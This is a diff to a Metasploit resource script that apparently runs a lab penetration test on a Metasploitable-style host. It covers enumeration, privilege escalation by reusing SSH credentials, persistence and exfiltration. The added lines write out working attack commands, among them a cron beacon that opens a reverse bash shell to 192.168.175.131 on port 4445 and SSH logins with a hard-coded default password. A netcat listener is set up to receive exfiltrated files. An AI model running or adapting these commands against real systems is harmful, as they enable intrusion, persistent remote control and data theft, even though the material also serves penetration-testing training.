@@ -43,10 +43,7 @@ run
 sleep 25
 sessions -l
 
-echo === 4.4 enumeration on the foothold ===
-sessions -i 1 -c "id; whoami; uname -a; pwd"
-sessions -i 1 -c "cat /etc/passwd | head -14; echo ---; netstat -ant 2>/dev/null | head -12"
-sessions -i 1 -c "ps -eo pid,user,cmd 2>/dev/null | head -12; echo ---; ls -la /home 2>/dev/null | head -10"
+echo === 4.4 enumeration: own console, see 4.4 block below ===
 
 echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
 use auxiliary/scanner/ssh/ssh_login
@@ -68,16 +65,20 @@ sleep 50
 sessions -l
 sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 4 -c "getuid; sysinfo"
 
-echo === 4.5 persistence: handler on 4445 and a cron beacon on the target ===
+echo === 4.5 persistence: the listener first ===
 use exploit/multi/handler
 set PAYLOAD cmd/unix/reverse_bash
 set LPORT 4445
 set ExitOnSession false
 exploit -j
-sleep 10
-sessions -i 2 -c "crontab -l 2>/dev/null; (crontab -l 2>/dev/null; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---; crontab -l"
-echo === 4.5 the beacon that reconnects by itself ===
-sleep 150
+sleep 8
+jobs -l
+echo === 4.5 cron running and no firewall in the way, on the target ===
+sessions -i 2 -c "/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null"
+echo === 4.5 install the beacon ===
+sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---installed; crontab -l"
+echo === 4.5 wait for the beacon to call back by itself ===
+sleep 200
 sessions -l
 
 echo === 4.6 exfiltration: dummy file on the target ===
@@ -94,6 +95,30 @@ echo === END PART 4 ===
 spool off
 exit
 RCEOF
+echo "=== kali firewall state before the run"
+sudo iptables -L -n 2>/dev/null | head -8
+echo "=== 4.4 enumeration in its own console, its own time limit ==="
+cat > /tmp/p4enum.rc <<'RCEOF'
+setg RHOSTS 192.168.175.135
+setg THREADS 4
+echo === 4.4 users seen over SMB ===
+use auxiliary/scanner/smb/smb_enumusers
+run
+echo === 4.4 shares seen over SMB ===
+use auxiliary/scanner/smb/smb_enumshares
+run
+echo === 4.4 services seen over TCP ===
+use auxiliary/scanner/portscan/tcp
+set PORTS 21,22,23,25,80,139,445,3306,3632,5432,6667,9001
+set TIMEOUT 10
+run
+exit
+RCEOF
+timeout 300 msfconsole -q -r /tmp/p4enum.rc 2>&1 | tail -120
+echo "enum_rc=$?"
+echo "=== 4.4 enumeration over the SSH foothold ==="
+sshpass -p msfadmin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 msfadmin@192.168.175.135 'id; echo ---users; cut -d: -f1,3 /etc/passwd | head -18; echo ---services; netstat -ant | head -16; echo ---home; ls -la /home' 2>&1
+
 pkill -f 'nc -lvnp 9001' 2>/dev/null; sleep 1
 rm -f /tmp/p4-9001-received.txt
 nohup nc -lvnp 9001 > /tmp/p4-9001-received.txt 2>/tmp/p4-9001.err < /dev/null &
